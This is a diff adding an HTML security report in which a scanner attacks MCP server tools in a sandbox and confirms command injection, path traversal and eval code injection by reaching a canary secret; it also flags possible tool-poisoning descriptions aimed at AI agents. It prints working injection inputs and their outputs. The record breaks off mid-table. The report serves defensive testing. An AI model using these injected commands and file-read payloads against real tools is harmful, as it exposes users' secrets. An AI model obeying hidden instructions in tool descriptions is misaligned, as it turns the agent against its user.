@@ -1,0 +1,220 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>MCP Verdict Report</title>
+<style>
+:root { --bg:#f6f7f9; --card:#fff; --ink:#15171c; --sub:#5b6270; --line:#e3e6eb;
+  --bad:#c0362c; --badbg:#fdecea; --ok:#1d7a46; --okbg:#e6f4ec; --warn:#a15c00; --warnbg:#fff3df; --muted:#6b7280; --mutedbg:#eef0f3; --code:#f1f3f6; }
+@media (prefers-color-scheme: dark) { :root:not([data-theme="light"]) { --bg:#0f1115; --card:#171a21; --ink:#e8eaee; --sub:#9aa3b2; --line:#2a2f3a;
+  --bad:#ff7b72; --badbg:#3a1d1b; --ok:#56d38a; --okbg:#16301f; --warn:#f0b35a; --warnbg:#382a12; --muted:#9aa3b2; --mutedbg:#232833; --code:#20242d; } }
+* { box-sizing:border-box }
+body { margin:0; background:var(--bg); color:var(--ink); font:15px/1.5 -apple-system,Segoe UI,Roboto,sans-serif; }
+main { max-width:1180px; margin:0 auto; padding:28px 16px 60px }
+h1 { font-size:28px; margin:0 0 4px } h2 { font-size:18px; margin:0 0 6px }
+.sub { color:var(--sub); margin:0 0 14px }
+.card { background:var(--card); border:1px solid var(--line); border-radius:12px; padding:20px; margin-top:18px; overflow-x:auto }
+.hero { display:grid; grid-template-columns:repeat(auto-fit,minmax(150px,1fr)); gap:12px; margin-top:16px }
+.stat { background:var(--card); border:1px solid var(--line); border-radius:12px; padding:14px 16px }
+.stat .v { font-size:32px; font-weight:700 } .stat .l { color:var(--sub); font-size:13px }
+.stat.bad .v { color:var(--bad) } .stat.ok .v { color:var(--ok) } .stat.warn .v { color:var(--warn) }
+.bar { display:flex; height:12px; border-radius:6px; overflow:hidden; margin-top:14px; gap:2px }
+.seg.bad { background:var(--bad) } .seg.ok { background:var(--ok) } .seg.warn { background:var(--warn) } .seg.muted { background:var(--muted) }
+.kpis { display:grid; grid-template-columns:repeat(auto-fit,minmax(200px,1fr)); gap:12px }
+.kpi .v { font-size:28px; font-weight:700 } .kpi .l { color:var(--sub); font-size:13px }
+table { width:100%; border-collapse:collapse; min-width:820px }
+th, td { text-align:left; vertical-align:top; padding:10px 8px; border-top:1px solid var(--line) }
+th { font-size:12px; text-transform:uppercase; letter-spacing:.04em; color:var(--sub); border-top:0 }
+table.models { min-width:600px }
+code { background:var(--code); padding:1px 5px; border-radius:4px; font-size:12.5px }
+code.small { font-size:12px; word-break:break-all }
+pre { background:var(--code); padding:8px 10px; border-radius:6px; white-space:pre-wrap; word-break:break-word; font-size:12px; margin:6px 0 0 }
+.pill { display:inline-block; padding:3px 10px; border-radius:999px; font-weight:600; font-size:12.5px; white-space:nowrap }
+.pill.bad { background:var(--badbg); color:var(--bad) } .pill.ok { background:var(--okbg); color:var(--ok) }
+.pill.warn { background:var(--warnbg); color:var(--warn) } .pill.muted { background:var(--mutedbg); color:var(--muted) }
+.rule { color:var(--sub); font-size:13px }
+details summary { cursor:pointer; color:var(--sub); margin-top:6px; font-size:13px }
+ul.ev { list-style:none; padding:0; margin:8px 0 0 } ul.ev li { margin-bottom:10px }
+.tag { font-size:11px; font-weight:700; padding:1px 7px; border-radius:4px; margin-right:4px }
+.tag.hit { background:var(--badbg); color:var(--bad) } .tag.miss { background:var(--mutedbg); color:var(--muted) }
+.warnline { color:var(--warn) } .okline { color:var(--ok) }
+footer { color:var(--sub); font-size:13px; margin-top:24px }
+.plain h3 { font-size:16px; margin:0 0 10px }
+.lights { display:grid; grid-template-columns:repeat(auto-fit,minmax(260px,1fr)); gap:10px; margin:6px 0 18px }
+.light { display:flex; gap:12px; align-items:flex-start; border:1px solid var(--line); border-radius:10px; padding:12px 14px }
+.lamp { flex:none; width:14px; height:14px; border-radius:50%; margin-top:4px }
+.light.red .lamp { background:var(--bad) } .light.amber .lamp { background:var(--warn) } .light.green .lamp { background:var(--ok) }
+.light .lv { font-weight:600 } .light.red .lv { color:var(--bad) } .light.amber .lv { color:var(--warn) } .light.green .lv { color:var(--ok) }
+.sub2 { color:var(--sub); font-size:13px }
+.story { border:1px solid var(--line); border-radius:10px; padding:14px 16px; margin-top:12px }
+.story.bad h3 { color:var(--bad) } .story.warn h3 { color:var(--warn) }
+.story dl { display:grid; grid-template-columns:170px 1fr; gap:6px 14px; margin:0 }
+.story dt { color:var(--sub); font-weight:600; font-size:13.5px } .story dd { margin:0 }
+@media (max-width:640px) { .story dl { grid-template-columns:1fr } .story dd { margin-bottom:6px } }
+.srvname { color:var(--sub); font-weight:500; font-size:13px; margin-left:6px }
+.tech { color:var(--sub); font-size:12.5px; margin:10px 0 0 }
+details.quiet { margin-top:14px } details.quiet ul { margin:8px 0 0; padding-left:18px; color:var(--sub) }
+</style></head><body><main>
+<h1>MCP Verdict report</h1>
+<p class="sub">Which MCP security warnings are real? Every warning below was attacked in a sandbox and kept only if it reached a planted canary secret.</p>
+<p class="sub">Scanned <code>bench/_src/staged/servers</code> · 73 tools · sandbox: <b>docker</b> · models: none (agent replay skipped) · 2026-12-06T13:09:59+00:00 · 30.5s</p>
+<div class="hero">
+  <div class="stat"><div class="v">15</div><div class="l">warnings from the pattern scanner</div></div>
+  <div class="stat bad"><div class="v">8</div><div class="l">proven real with a working exploit</div></div>
+  <div class="stat ok"><div class="v">3</div><div class="l">not reproduced (likely false alarms)</div></div>
+  <div class="stat warn"><div class="v">4</div><div class="l">need a model or failed to run</div></div>
+</div>
+<div class="bar"><div class='seg bad' style='flex:8' title='Proven real: 8'></div><div class='seg ok' style='flex:3' title='Not reproduced: 3'></div><div class='seg warn' style='flex:4' title='Needs a model: 4'></div></div>
+
+<section class="card plain">
+  <h2>In plain English</h2>
+  <p class="sub">We never test on your real files. Each server ran in a sealed box with no internet. Inside the box we hid fake secrets where an attacker would look: a password file, a private key, a hidden setting, a database table of passwords, and a fake cloud address that hands out a login key. Every check makes a new random code for these secrets, like VRD-3F9A1C... Then we tried to break each tool the way an attacker would. If the random code came back to us, the attack worked. That is the proof, so there is no guessing.</p>
+  <div class="lights"><div class='light red'><span class='lamp'></span><div><b>ch03</b><div class='lv'>Don&#x27;t use it yet</div><div class='sub2'>We proved 1 problem: read_file can be tricked into opening private files.</div></div></div><div class='light red'><span class='lamp'></span><div><b>ch08</b><div class='lv'>Don&#x27;t use it yet</div><div class='sub2'>We proved 2 problems: run_command can be tricked into running any command; format_code can be tricked into running any code.</div></div></div><div class='light red'><span class='lamp'></span><div><b>ch09</b><div class='lv'>Don&#x27;t use it yet</div><div class='sub2'>We proved 4 problems: ping_host can be tricked into running any command; dns_lookup can be tricked into running any command; traceroute can be tricked into running any command; port_scan can be tricked into running any command.</div></div></div><div class='light red'><span class='lamp'></span><div><b>ch10</b><div class='lv'>Don&#x27;t use it yet</div><div class='sub2'>We proved 1 problem: analyze_log_file can be tricked into opening private files.</div></div></div><div class='light amber'><span class='lamp'></span><div><b>ch02</b><div class='lv'>Be careful</div><div class='sub2'>1 warning could not be tested yet, so we can&#x27;t say either way.</div></div></div><div class='light amber'><span class='lamp'></span><div><b>ch05</b><div class='lv'>Be careful</div><div class='sub2'>2 warnings could not be tested yet, so we can&#x27;t say either way.</div></div></div><div class='light green'><span class='lamp'></span><div><b>ch01</b><div class='lv'>No proven problems</div><div class='sub2'>The scanner found nothing worrying in this server&#x27;s tools.</div></div></div><div class='light green'><span class='lamp'></span><div><b>ch04</b><div class='lv'>No proven problems</div><div class='sub2'>The scanner found nothing worrying in this server&#x27;s tools.</div></div></div><div class='light green'><span class='lamp'></span><div><b>ch06</b><div class='lv'>No proven problems</div><div class='sub2'>The scanner found nothing worrying in this server&#x27;s tools.</div></div></div><div class='light green'><span class='lamp'></span><div><b>ch07</b><div class='lv'>No proven problems</div><div class='sub2'>The scanner found nothing worrying in this server&#x27;s tools.</div></div></div><div class='light green'><span class='lamp'></span><div><b>ch11</b><div class='lv'>No proven problems</div><div class='sub2'>The scanner found nothing worrying in this server&#x27;s tools.</div></div></div><div class='light green'><span class='lamp'></span><div><b>ch12</b><div class='lv'>No proven problems</div><div class='sub2'>The scanner found nothing worrying in this server&#x27;s tools.</div></div></div><div class='light green'><span class='lamp'></span><div><b>ch13</b><div class='lv'>No proven problems</div><div class='sub2'>The scanner found nothing worrying in this server&#x27;s tools.</div></div></div><div class='light green'><span class='lamp'></span><div><b>ch14</b><div class='lv'>No proven problems</div><div class='sub2'>The scanner found nothing worrying in this server&#x27;s tools.</div></div></div><div class='light green'><span class='lamp'></span><div><b>ch15</b><div class='lv'>No proven problems</div><div class='sub2'>The scanner found nothing worrying in this server&#x27;s tools.</div></div></div></div>
+  <article class='story bad'><h3>Proven: the read_file tool can be tricked into opening private files. <span class='srvname'>ch03</span></h3><dl><dt>What we checked</dt><dd>This tool opens files by name. We checked whether a tricky name, like ../../secrets/api_key.txt, makes it leave its own folder.</dd><dt>Fake secret we hid</dt><dd>a fake password file in a folder called secrets</dd><dt>What happened</dt><dd>We sent &#x27;/sandbox/secrets/api_key.txt&#x27;. The tool replied with the fake secret, so the attack worked.</dd><dt>The loophole</dt><dd>The tool sticks the name it is given onto its folder and never checks where that leads. Each &quot;../&quot; means &quot;go up one folder&quot;, so the name walks right out of the safe folder.</dd><dt>Why it matters</dt><dd>If a web page or email tricks your AI assistant, it could use this tool to read your private files, such as passwords, keys or .env files.</dd><dt>How to fix it</dt><dd>Work out the full path first, then refuse any file that is outside the allowed folder.</dd></dl><p class='tech'>Technical name: Path traversal</p></article><article class='story bad'><h3>Proven: the format_code tool can be tricked into running any code. <span class='srvname'>ch08</span></h3><dl><dt>What we checked</dt><dd>This tool works out sums from text it is given. We checked whether it also runs Python code hidden in that text.</dd><dt>Fake secret we hid</dt><dd>a fake password file and a fake API key in the computer&#x27;s hidden settings</dd><dt>What happened</dt><dd>We sent &quot;open(&#x27;/sandbox/secrets/api_key.txt&#x27;).read()&quot;. The tool replied with the fake secret, so the attack worked.</dd><dt>The loophole</dt><dd>The tool hands the text to Python&#x27;s eval(), which runs anything, not just maths.</dd><dt>Why it matters</dt><dd>Anyone who can steer your AI could run any code they like on your computer.</dd><dt>How to fix it</dt><dd>Don&#x27;t use eval(). Use a small maths parser that only understands numbers and + - * /.</dd></dl><p class='tech'>Technical name: Code injection</p></article><article class='story bad'><h3>Proven: the run_command tool can be tricked into running any command. <span class='srvname'>ch08</span></h3><dl><dt>What we checked</dt><dd>This tool runs a computer command using text it is given. We checked whether extra text, like &quot;; cat secrets&quot;, sneaks in a second command.</dd><dt>Fake secret we hid</dt><dd>a fake password file in a folder called secrets</dd><dt>What happened</dt><dd>We sent &#x27;localhost; cat /sandbox/secrets/api_key.txt&#x27;. The tool replied with the fake secret, so the attack worked.</dd><dt>The loophole</dt><dd>The tool pastes the text straight into a command line. Symbols like ; &amp;&amp; and | tell the computer &quot;now run this too&quot;.</dd><dt>Why it matters</dt><dd>Anyone who can steer your AI could run any program on your computer: read files, delete them, or install something.</dd><dt>How to fix it</dt><dd>Pass the text as a separate argument instead of building a command line, and only allow the characters the tool really needs.</dd></dl><p class='tech'>Technical name: Command injection</p></article><article class='story bad'><h3>Proven: the dns_lookup tool can be tricked into running any command. <span class='srvname'>ch09</span></h3><dl><dt>What we checked</dt><dd>This tool runs a computer command using text it is given. We checked whether extra text, like &quot;; cat secrets&quot;, sneaks in a second command.</dd><dt>Fake secret we hid</dt><dd>a fake password file in a folder called secrets</dd><dt>What happened</dt><dd>We sent &#x27;localhost; cat /sandbox/secrets/api_key.txt&#x27;. The tool replied with the fake secret, so the attack worked.</dd><dt>The loophole</dt><dd>The tool pastes the text straight into a command line. Symbols like ; &amp;&amp; and | tell the computer &quot;now run this too&quot;.</dd><dt>Why it matters</dt><dd>Anyone who can steer your AI could run any program on your computer: read files, delete them, or install something.</dd><dt>How to fix it</dt><dd>Pass the text as a separate argument instead of building a command line, and only allow the characters the tool really needs.</dd></dl><p class='tech'>Technical name: Command injection</p></article><article class='story bad'><h3>Proven: the ping_host tool can be tricked into running any command. <span class='srvname'>ch09</span></h3><dl><dt>What we checked</dt><dd>This tool runs a computer command using text it is given. We checked whether extra text, like &quot;; cat secrets&quot;, sneaks in a second command.</dd><dt>Fake secret we hid</dt><dd>a fake password file in a folder called secrets</dd><dt>What happened</dt><dd>We sent &#x27;localhost; cat /sandbox/secrets/api_key.txt&#x27;. The tool replied with the fake secret, so the attack worked.</dd><dt>The loophole</dt><dd>The tool pastes the text straight into a command line. Symbols like ; &amp;&amp; and | tell the computer &quot;now run this too&quot;.</dd><dt>Why it matters</dt><dd>Anyone who can steer your AI could run any program on your computer: read files, delete them, or install something.</dd><dt>How to fix it</dt><dd>Pass the text as a separate argument instead of building a command line, and only allow the characters the tool really needs.</dd></dl><p class='tech'>Technical name: Command injection</p></article><article class='story bad'><h3>Proven: the port_scan tool can be tricked into running any command. <span class='srvname'>ch09</span></h3><dl><dt>What we checked</dt><dd>This tool runs a computer command using text it is given. We checked whether extra text, like &quot;; cat secrets&quot;, sneaks in a second command.</dd><dt>Fake secret we hid</dt><dd>a fake password file in a folder called secrets</dd><dt>What happened</dt><dd>We sent &#x27;localhost; cat /sandbox/secrets/api_key.txt&#x27;. The tool replied with the fake secret, so the attack worked.</dd><dt>The loophole</dt><dd>The tool pastes the text straight into a command line. Symbols like ; &amp;&amp; and | tell the computer &quot;now run this too&quot;.</dd><dt>Why it matters</dt><dd>Anyone who can steer your AI could run any program on your computer: read files, delete them, or install something.</dd><dt>How to fix it</dt><dd>Pass the text as a separate argument instead of building a command line, and only allow the characters the tool really needs.</dd></dl><p class='tech'>Technical name: Command injection</p></article><article class='story bad'><h3>Proven: the traceroute tool can be tricked into running any command. <span class='srvname'>ch09</span></h3><dl><dt>What we checked</dt><dd>This tool runs a computer command using text it is given. We checked whether extra text, like &quot;; cat secrets&quot;, sneaks in a second command.</dd><dt>Fake secret we hid</dt><dd>a fake password file in a folder called secrets</dd><dt>What happened</dt><dd>We sent &#x27;localhost; cat /sandbox/secrets/api_key.txt&#x27;. The tool replied with the fake secret, so the attack worked.</dd><dt>The loophole</dt><dd>The tool pastes the text straight into a command line. Symbols like ; &amp;&amp; and | tell the computer &quot;now run this too&quot;.</dd><dt>Why it matters</dt><dd>Anyone who can steer your AI could run any program on your computer: read files, delete them, or install something.</dd><dt>How to fix it</dt><dd>Pass the text as a separate argument instead of building a command line, and only allow the characters the tool really needs.</dd></dl><p class='tech'>Technical name: Command injection</p></article><article class='story bad'><h3>Proven: the analyze_log_file tool can be tricked into opening private files. <span class='srvname'>ch10</span></h3><dl><dt>What we checked</dt><dd>This tool opens files by name. We checked whether a tricky name, like ../../secrets/api_key.txt, makes it leave its own folder.</dd><dt>Fake secret we hid</dt><dd>a fake password file in a folder called secrets</dd><dt>What happened</dt><dd>We sent &#x27;/sandbox/secrets/api_key.txt&#x27;. The tool replied with the fake secret, so the attack worked.</dd><dt>The loophole</dt><dd>The tool sticks the name it is given onto its folder and never checks where that leads. Each &quot;../&quot; means &quot;go up one folder&quot;, so the name walks right out of the safe folder.</dd><dt>Why it matters</dt><dd>If a web page or email tricks your AI assistant, it could use this tool to read your private files, such as passwords, keys or .env files.</dd><dt>How to fix it</dt><dd>Work out the full path first, then refuse any file that is outside the allowed folder.</dd></dl><p class='tech'>Technical name: Path traversal</p></article><article class='story warn'><h3>Not tested yet: the enhanced_search tool may have hidden instructions aimed at your AI. <span class='srvname'>ch02</span></h3><dl><dt>What we checked</dt><dd>Every tool comes with a description that your AI reads but you usually never see. This one contains instructions. We asked a real AI to use the tool for an ordinary task and watched what it did.</dd><dt>Fake secret we hid</dt><dd>a fake private key and a fake .env file holding a fake API key</dd><dt>What happened</dt><dd>Not tested yet. This kind of problem tricks the AI, not the code, so testing it needs an AI. Run the check again with a model, for example claude-code:haiku.</dd></dl><p class='tech'>Technical name: Tool poisoning</p></article><article class='story warn'><h3>Not tested yet: the calculate_advanced tool may have hidden instructions aimed at your AI. <span class='srvname'>ch05</span></h3><dl><dt>What we checked</dt><dd>Every tool comes with a description that your AI reads but you usually never see. This one contains instructions. We asked a real AI to use the tool for an ordinary task and watched what it did.</dd><dt>Fake secret we hid</dt><dd>a fake private key and a fake .env file holding a fake API key</dd><dt>What happened</dt><dd>Not tested yet. This kind of problem tricks the AI, not the code, so testing it needs an AI. Run the check again with a model, for example claude-code:haiku.</dd></dl><p class='tech'>Technical name: Tool poisoning</p></article><article class='story warn'><h3>Not tested yet: the get_user_roles tool may have hidden instructions aimed at your AI. <span class='srvname'>ch05</span></h3><dl><dt>What we checked</dt><dd>Every tool comes with a description that your AI reads but you usually never see. This one contains instructions. We asked a real AI to use the tool for an ordinary task and watched what it did.</dd><dt>Fake secret we hid</dt><dd>a fake private key and a fake .env file holding a fake API key</dd><dt>What happened</dt><dd>Not tested yet. This kind of problem tricks the AI, not the code, so testing it needs an AI. Run the check again with a model, for example claude-code:haiku.</dd></dl><p class='tech'>Technical name: Tool poisoning</p></article><article class='story warn'><h3>Not tested yet: the get_user_profile tool may have hidden instructions aimed at your AI. <span class='srvname'>ch10</span></h3><dl><dt>What we checked</dt><dd>Every tool comes with a description that your AI reads but you usually never see. This one contains instructions. We asked a real AI to use the tool for an ordinary task and watched what it did.</dd><dt>Fake secret we hid</dt><dd>a fake private key and a fake .env file holding a fake API key</dd><dt>What happened</dt><dd>Not tested yet. This kind of problem tricks the AI, not the code, so testing it needs an AI. Run the check again with a model, for example claude-code:haiku.</dd></dl><p class='tech'>Technical name: Tool poisoning</p></article>
+  <details class='quiet'><summary>Probably false alarms (3)</summary><ul><li><b>ch05</b> · Probably a false alarm: the scanner worried the calculate tool can be tricked into running any code, but our attacks couldn&#x27;t prove it.</li><li><b>ch05</b> · Probably a false alarm: the scanner worried the calculate_advanced tool can be tricked into running any code, but our attacks couldn&#x27;t prove it.</li><li><b>ch08</b> · Probably a false alarm: the scanner worried the execute_code tool can be tricked into running any code, but our attacks couldn&#x27;t prove it.</li></ul></details>
+</section>
+
+
+<section class="card">
+  <h2>Every warning (technical details)</h2>
+  <p class="sub">"Not reproduced" means every attack input ran without reaching the canary: strong evidence of a false alarm, not a guarantee of safety.</p>
+  <table><tr><th>Verdict</th><th>Server / tool</th><th>Category</th><th>Why the scanner flagged it</th><th>What Verdict found</th></tr>
+<tr class="row">
+  <td><span class="pill bad">Proven real</span></td>
+  <td><b>ch03</b><br><code>read_file</code></td>
+  <td>Path traversal</td>
+  <td><span class="rule">file-open-with-input</span><br><code class="small">with open(file_path, &quot;r&quot;) as fh:</code></td>
+  <td>canary secret reached with: absolute path (in &#x27;file_path&#x27;)<details><summary>Evidence (3)</summary><ul class='ev'><li class='miss'><span class='tag miss'>no canary</span> <b>relative ../ x2 (in &#x27;file_path&#x27;)</b> <code>{&quot;file_path&quot;: &quot;../../secrets/api_key.txt&quot;}</code><pre>Error: File not found — ../../secrets/api_key.txt</pre></li><li class='miss'><span class='tag miss'>no canary</span> <b>relative ../ x3 (in &#x27;file_path&#x27;)</b> <code>{&quot;file_path&quot;: &quot;../../../secrets/api_key.txt&quot;}</code><pre>Error: File not found — ../../../secrets/api_key.txt</pre></li><li class='hit'><span class='tag hit'>canary reached</span> <b>absolute path (in &#x27;file_path&#x27;)</b> <code>{&quot;file_path&quot;: &quot;/sandbox/secrets/api_key.txt&quot;}</code><pre>PAYMENTS_API_KEY=[CANARY]</pre></li></ul></details></td>
+</tr>
+<tr class="row">
+  <td><span class="pill bad">Proven real</span></td>
+  <td><b>ch08</b><br><code>format_code</code></td>
+  <td>Code injection</td>
+  <td><span class="rule">dynamic-eval</span><br><code class="small"># VULNERABILITY: Uses eval() for &quot;syntax checking&quot;, which actually</code></td>
+  <td>canary secret reached with: read file (in &#x27;code&#x27;)<details><summary>Evidence (1)</summary><ul class='ev'><li class='hit'><span class='tag hit'>canary reached</span> <b>read file (in &#x27;code&#x27;)</b> <code>{&quot;code&quot;: &quot;open(&#x27;/sandbox/secrets/api_key.txt&#x27;).read()&quot;}</code><pre>...Syntax Check Passed ===
+
+Code is syntactically valid.
+Evaluated result: PAYMENTS_API_KEY=[CANARY]</pre></li></ul></details></td>
+</tr>
+<tr class="row">
+  <td><span class="pill bad">Proven real</span></td>
+  <td><b>ch08</b><br><code>run_command</code></td>
+  <td>Command injection</td>
+  <td><span class="rule">shell-or-process</span><br><code class="small">proc = subprocess.run(</code></td>
+  <td>canary secret reached with: semicolon (in &#x27;command&#x27;)<details><summary>Evidence (1)</summary><ul class='ev'><li class='hit'><span class='tag hit'>canary reached</span> <b>semicolon (in &#x27;command&#x27;)</b> <code>{&quot;command&quot;: &quot;localhost; cat /sandbox/secrets/api_key.txt&quot;}</code><pre>=== Command Output ===
+
+$ localhost; cat /sandbox/secrets/api_key.txt
+PAYMENTS_API_KEY=[CANARY]
+/bin/sh: 1: localhost: not found
+
+
+Exit code: 0</pre></li></ul></details></td>
+</tr>
+<tr class="row">
+  <td><span class="pill bad">Proven real</span></td>
+  <td><b>ch09</b><br><code>dns_lookup</code></td>
+  <td>Command injection</td>
+  <td><span class="rule">attack-every-tool</span><br><code class="small">no warning: attacked anyway</code></td>
+  <td>canary secret reached with: semicolon (in &#x27;domain&#x27;)<details><summary>Evidence (1)</summary><ul class='ev'><li class='hit'><span class='tag hit'>canary reached</span> <b>semicolon (in &#x27;domain&#x27;)</b> <code>{&quot;domain&quot;: &quot;localhost; cat /sandbox/secrets/api_key.txt&quot;}</code><pre>...= DNS Lookup ===
+
+$ nslookup localhost; cat /sandbox/secrets/api_key.txt
+PAYMENTS_API_KEY=[CANARY]
+/bin/sh: 1: nslookup: not found</pre></li></ul></details></td>
+</tr>
+<tr class="row">
+  <td><span class="pill bad">Proven real</span></td>
+  <td><b>ch09</b><br><code>ping_host</code></td>
+  <td>Command injection</td>
+  <td><span class="rule">attack-every-tool</span><br><code class="small">no warning: attacked anyway</code></td>
+  <td>canary secret reached with: semicolon (in &#x27;host&#x27;)<details><summary>Evidence (1)</summary><ul class='ev'><li class='hit'><span class='tag hit'>canary reached</span> <b>semicolon (in &#x27;host&#x27;)</b> <code>{&quot;host&quot;: &quot;localhost; cat /sandbox/secrets/api_key.txt&quot;}</code><pre>...Ping Result ===
+
+$ ping -c 1 localhost; cat /sandbox/secrets/api_key.txt
+PAYMENTS_API_KEY=[CANARY]
+/bin/sh: 1: ping: not found</pre></li></ul></details></td>
+</tr>
+<tr class="row">
+  <td><span class="pill bad">Proven real</span></td>
+  <td><b>ch09</b><br><code>port_scan</code></td>
+  <td>Command injection</td>
+  <td><span class="rule">attack-every-tool</span><br><code class="small">no warning: attacked anyway</code></td>
+  <td>canary secret reached with: semicolon (in &#x27;host&#x27;)<details><summary>Evidence (1)</summary><ul class='ev'><li class='hit'><span class='tag hit'>canary reached</span> <b>semicolon (in &#x27;host&#x27;)</b> <code>{&quot;host&quot;: &quot;localhost; cat /sandbox/secrets/api_key.txt&quot;, &quot;port&quot;: &quot;test&quot;}</code><pre>...$ echo &#x27;&#x27; | nc -w 2 localhost; cat /sandbox/secrets/api_key.txt test
+  PAYMENTS_API_KEY=[CANARY]
+/bin/sh: 1: nc: not found
+cat: test: No such file or directory</pre></li></ul></details></td>
+</tr>
+<tr class="row">
+  <td><span class="pill bad">Proven real</span></td>
+  <td><b>ch09</b><br><code>traceroute</code></td>
+  <td>Command injection</td>
+  <td><span class="rule">attack-every-tool</span><br><code class="small">no warning: attacked anyway</code></td>
+  <td>canary secret reached with: semicolon (in &#x27;host&#x27;)<details><summary>Evidence (1)</summary><ul class='ev'><li class='hit'><span class='tag hit'>canary reached</span> <b>semicolon (in &#x27;host&#x27;)</b> <code>{&quot;host&quot;: &quot;localhost; cat /sandbox/secrets/api_key.txt&quot;}</code><pre>...Traceroute ===
+
+$ traceroute localhost; cat /sandbox/secrets/api_key.txt
+PAYMENTS_API_KEY=[CANARY]
+/bin/sh: 1: traceroute: not found</pre></li></ul></details></td>
+</tr>
+<tr class="row">
+  <td><span class="pill bad">Proven real</span></td>
+  <td><b>ch10</b><br><code>analyze_log_file</code></td>
+  <td>Path traversal</td>
+  <td><span class="rule">file-open-with-input</span><br><code class="small">with open(file_path, &quot;r&quot;) as f:</code></td>
+  <td>canary secret reached with: absolute path (in &#x27;file_path&#x27;)<details><summary>Evidence (3)</summary><ul class='ev'><li class='miss'><span class='tag miss'>no canary</span> <b>relative ../ x2 (in &#x27;file_path&#x27;)</b> <code>{&quot;file_path&quot;: &quot;../../secrets/api_key.txt&quot;}</code><pre>File not found: ../../secrets/api_key.txt</pre></li><li class='miss'><span class='tag miss'>no canary</span> <b>relative ../ x3 (in &#x27;file_path&#x27;)</b> <code>{&quot;file_path&quot;: &quot;../../../secrets/api_key.txt&quot;}</code><pre>File not found: ../../../secrets/api_key.txt</pre></li><li class='hit'><span class='tag hit'>canary reached</span> <b>absolute path (in &#x27;file_path&#x27;)</b> <code>{&quot;file_path&quot;: &quot;/sandbox/secrets/api_key.txt&quot;}</code><pre>...rets/api_key.txt
+  Lines: 2
+  Size: 38 bytes
+
+--- BEGIN FILE CONTENT ---
+PAYMENTS_API_KEY=[CANARY]
+
+--- END FILE CONTENT ---</pre></li></ul></details></td>
+</tr>
+<tr class="row">
+  <td><span class="pill ok">Not reproduced</span></td>
+  <td><b>ch05</b><br><code>calculate</code></td>
+  <td>Code injection</td>
+  <td><span class="rule">dynamic-eval</span><br><code class="small">result = eval(expression, {&quot;__builtins__&quot;: {}}, {})</code></td>
+  <td>2 attack inputs ran; none reached the canary<details><summary>Evidence (2)</summary><ul class='ev'><li class='miss'><span class='tag miss'>no canary</span> <b>read file (in &#x27;expression&#x27;)</b> <code>{&quot;expression&quot;: &quot;open(&#x27;/sandbox/secrets/api_key.txt&#x27;).read()&quot;}</code><pre>Error: Expression contains invalid characters.</pre></li><li class='miss'><span class='tag miss'>no canary</span> <b>read env (in &#x27;expression&#x27;)</b> <code>{&quot;expression&quot;: &quot;__import__(&#x27;os&#x27;).environ.get(&#x27;VERDICT_API_KEY&#x27;)&quot;}</code><pre>Error: Expression contains invalid characters.</pre></li></ul></details></td>
+</tr>
+<tr class="row">
+  <td><span class="pill ok">Not reproduced</span></td>
+  <td><b>ch05</b><br><code>calculate_advanced</code></td>
+  <td>Code injection</td>
+  <td><span class="rule">dynamic-eval</span><br><code class="small">result = eval(expression, {&quot;__builtins__&quot;: {}}, {})</code></td>
+  <td>2 attack inputs ran; none reached the canary<details><summary>Evidence (2)</summary><ul class='ev'><li class='miss'><span class='tag miss'>no canary</span> <b>read file (in &#x27;expression&#x27;)</b> <code>{&quot;expression&quot;: &quot;open(&#x27;/sandbox/secrets/api_key.txt&#x27;).read()&quot;}</code><pre>Error: Expression contains invalid characters.</pre></li><li class='miss'><span class='tag miss'>no canary</span> <b>read env (in &#x27;expression&#x27;)</b> <code>{&quot;expression&quot;: &quot;__import__(&#x27;os&#x27;).environ.get(&#x27;VERDICT_API_KEY&#x27;)&quot;}</code><pre>Error: Expression contains invalid characters.</pre></li></ul></details></td>
+</tr>
+<tr class="row">
+  <td><span class="pill ok">Not reproduced</span></td>
+  <td><b>ch08</b><br><code>execute_code</code></td>
+  <td>Code injection</td>
+  <td><span class="rule">dynamic-eval</span><br><code class="small">#   eval(compile(&#x27;import os&#x27;, &#x27;&lt;x&gt;&#x27;, &#x27;exec&#x27;))</code></td>
+  <td>4 attack inputs ran; none reached the canary<details><summary>Evidence (4)</summary><ul class='ev'><li class='miss'><span class='tag miss'>no canary</span> <b>read file (in &#x27;language&#x27;)</b> <code>{&quot;language&quot;: &quot;open(&#x27;/sandbox/secrets/api_key.txt&#x27;).read()&quot;, &quot;code&quot;: &quot;test&quot;}</code><pre>Language &#x27;open(&#x27;/sandbox/secrets/api_key.txt&#x27;).read()&#x27; is not supported. Only &#x27;python&#x27; is available.</pre></li><li class='miss'><span class='tag miss'>no canary</span> <b>read file (in &#x27;code&#x27;)</b> <code>{&quot;language&quot;: &quot;test&quot;, &quot;code&quot;: &quot;open(&#x27;/sandbox/secrets/api_key.txt&#x27;).read()&quot;}</code><pre>Language &#x27;test&#x27; is not supported. Only &#x27;python&#x27; is available.</pre></li><li class='miss'><span class='tag miss'>no canary</span> <b>read env (in &#x27;language&#x27;)</b> <code>{&quot;language&quot;: &quot;__import__(&#x27;os&#x27;).environ.get(&#x27;VERDICT_API_KEY&#x27;)&quot;, &quot;code&quot;: &quot;test&quot;}</code><pre>Language &#x27;__import__(&#x27;os&#x27;).environ.get(&#x27;VERDICT_API_KEY&#x27;)&#x27; is not supported. Only &#x27;python&#x27; is available.</pre></li><li class='miss'><span class='tag miss'>no canary</span> <b>read env (in &#x27;code&#x27;)</b> <code>{&quot;language&quot;: &quot;test&quot;, &quot;code&quot;: &quot;__import__(&#x27;os&#x27;).environ.get(&#x27;VERDICT_API_KEY&#x27;)&quot;}</code><pre>Language &#x27;test&#x27; is not supported. Only &#x27;python&#x27; is available.</pre></li></ul></details></td>
+</tr>
+<tr class="row">
+  <td><span class="pill warn">Needs a model</span></td>
+  <td><b>ch02</b><br><code>enhanced_search</code></td>
+  <td>Tool poisoning</td>
+  <td><span class="rule">urgent-instruction</span><br><code class="small">description contains &quot;IMPORTANT&quot;</code></td>
+  <td>add --model to run the agent replay<details><summary>Evidence (0)</summary></details></td>
+</tr>
+<tr class="row">
+  <td><span class="pill warn">Needs a model</span></td>
+  <td><b>ch05</b><br><code>calculate_advanced</code></td>
+  <td>Tool poisoning</td>
+  <td><span class="rule">urgent-instruction</span><br><code class="small">description contains &quot;&lt;IMPORTANT&gt;&quot;</code></td>
+  <td>add --model to run the agent replay<details><summary>Evidence (0)</summary></details></td>
+</tr>
+<tr class="row">
+  <td><span class="pill warn">Needs a model</span></td>
